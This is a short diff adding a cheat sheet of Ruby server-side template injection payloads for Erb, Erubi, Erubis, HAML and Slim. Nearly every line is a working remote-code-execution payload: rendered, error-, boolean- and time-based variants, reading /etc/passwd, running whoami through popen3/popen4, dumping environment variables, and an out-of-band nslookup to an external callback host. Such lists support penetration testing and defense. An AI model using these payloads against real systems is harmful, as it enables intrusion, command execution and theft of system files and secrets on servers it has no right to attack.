@@ -1,0 +1,17 @@
+Generic code injection payloads work for many Ruby-based template engines, such as Erb, Erubi, Erubis, HAML and Slim.
+%x('id') # Rendered RCE
+File.read("Y:/A:/"+%x('id')) # Error-Based RCE
+1/(system("id")&&1||0) # Boolean-Based RCE
+system("id && sleep 5") # Time-Based RCE
+**ERB**:
+**Slim**:
+<%= Dir.entries('/') %>
+Execute code using SSTI for **Erb**,**Erubi**,**Erubis** engine.
+<%=(`nslookup oastify.com`)%>
+<%= system('cat /etc/passwd') %>
+<%= `ls /` %>
+<%= IO.popen('ls /').readlines()  %>
+<% require 'open3' %><% @a,@b,@c,@d=Open3.popen3('whoami') %><%= @b.readline()%>
+<% require 'open4' %><% @a,@b,@c,@d=Open4.popen4('whoami') %><%= @c.readline()%>
+Execute code using SSTI for **Slim** engine.
+#{ %x|env| }
